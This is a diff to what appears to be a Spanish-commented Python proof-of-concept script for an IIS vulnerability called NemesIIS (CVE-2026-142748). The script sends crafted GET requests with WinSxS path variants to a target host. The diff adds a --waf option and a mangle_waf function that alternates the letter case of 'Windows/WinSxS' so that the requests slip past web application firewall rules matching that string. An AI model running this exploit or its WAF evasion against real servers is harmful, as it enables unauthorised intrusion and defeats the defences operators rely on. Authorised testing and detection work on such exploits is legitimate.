@@ -32,10 +32,21 @@ def send(host, port, tls, req, timeout=12):
     except socket.timeout: pass
     s.close(); return b
 
+def mangle_waf(path):
+    """Alterna mayus/minus en 'Windows/WinSxS': evade un WAF que bloquee por
+    coincidencia literal de esa cadena exacta, sin cambiar el exploit en si (el
+    sistema de archivos de Windows no distingue mayusculas/minusculas).
+    De dr34mhacks/NemesIIS-CVE-2026-142748-POC."""
+    mangled = "".join(c.upper() if i % 2 else c.lower() for i, c in enumerate("Windows/WinSxS"))
+    return path.replace("Windows/WinSxS", mangled)
+
+
 def main():
-    host = sys.argv[1]; port = int(sys.argv[2]) if len(sys.argv) > 2 else 443
-    tls = (sys.argv[3] if len(sys.argv) > 3 else "https") == "https"
-    print(f"=== NemesIIS (CVE-2026-142748) chequeo definitivo: {host}:{port} tls={tls} ===")
+    waf = "--waf" in sys.argv
+    args = [a for a in sys.argv[1:] if a != "--waf"]
+    host = args[0]; port = int(args[1]) if len(args) > 1 else 443
+    tls = (args[2] if len(args) > 2 else "https") == "https"
+    print(f"=== NemesIIS (CVE-2026-142748) chequeo definitivo: {host}:{port} tls={tls} {'[WAF bypass: mayus/minus alternadas]' if waf else ''} ===")
     print(f"Variantes a probar: {len(VEH)} (carpetas WinSxS + paginas alternativas)\n")
     results = []
     vulnerable = None
@@ -44,6 +55,7 @@ def main():
     for i, (d, page) in enumerate(VEH, 1):
         nonce = uuid.uuid4().hex[:8]
         path = P.path_universal(d, nonce, page=page)
+        if waf: path = mangle_waf(path)
         req = (f"GET {path} HTTP/1.1\r\nHost: {host}\r\nUser-Agent: nemesiis-cve-2026-142748-poc\r\n"
                f"Accept: */*\r\nConnection: close\r\n\r\n").encode("ascii")
         try:
